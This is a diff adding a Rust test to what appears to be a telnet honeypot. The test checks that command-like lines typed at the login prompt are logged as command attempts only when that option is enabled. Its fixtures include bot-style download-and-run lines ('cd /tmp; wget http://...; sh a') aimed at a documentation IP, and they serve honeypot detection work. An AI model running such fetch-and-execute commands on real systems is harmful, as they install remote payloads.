@@ -601,3 +601,66 @@ async fn profiles_select_prompts_and_explicit_settings_win() {
     drop(s);
     h.stop().await;
 }
+
+/// #103 (agreed, field rev 1): username-prompt lines that look like commands become `command.attempt` events when turned
+/// on; never a password line, and nothing when off (the default).
+#[tokio::test]
+async fn command_lines_become_command_attempts_only_when_turned_on() {
+    for on in [true, false] {
+        let h = start(
+            TelnetConfig {
+                command_events: on,
+                ..fast_config()
+            },
+            PasswordPolicy::Plain,
+        )
+        .await;
+        let mut s = TcpStream::connect(h.addr).await.unwrap();
+        let mut seen = Vec::new();
+        for (user, pass) in [
+            ("enable", "sh"),
+            ("root", "wget http://192.0.2.9/b"),
+            ("cd /tmp; wget http://u:p@192.0.2.9/a?k=v; sh a", "x"),
+        ] {
+            read_until(&mut s, &mut seen, b"login: ").await;
+            seen.clear();
+            s.write_all(format!("{user}\r\n").as_bytes()).await.unwrap();
+            read_until(&mut s, &mut seen, b"Password: ").await;
+            s.write_all(format!("{pass}\r\n").as_bytes()).await.unwrap();
+            read_until(&mut s, &mut seen, b"Login incorrect").await;
+        }
+        read_to_close(&mut s, &mut seen).await;
+        let events = h.stop().await;
+        let commands: Vec<_> = events
+            .iter()
+            .filter_map(|e| match &e.body {
+                EventBody::CommandAttempt(c) => Some(c),
+                _ => None,
+            })
+            .collect();
+        if !on {
+            assert!(commands.is_empty());
+            continue;
+        }
+        assert_eq!(commands.len(), 2, "never from a password line");
+        assert_eq!(commands[0].command.get(), 1);
+        assert_eq!(commands[0].line, "enable");
+        assert_eq!(commands[0].urls, None);
+        assert_eq!(commands[1].command.get(), 2);
+        assert_eq!(
+            commands[1].context,
+            chimera_event::CommandContext::TelnetLogin
+        );
+        // Userinfo, query and fragment are stripped inside the line as well as in urls.
+        assert_eq!(commands[1].line, "cd /tmp; wget http://192.0.2.9/a; sh a");
+        assert_eq!(
+            commands[1].urls.as_deref(),
+            Some(&["http://192.0.2.9/a".to_owned()][..])
+        );
+        // The auth attempts are recorded as before.
+        assert_eq!(auth_attempts(&events).len(), 3);
+        for e in &events {
+            Event::from_json(&serde_json::to_string(e).unwrap()).unwrap();
+        }
+    }
+}
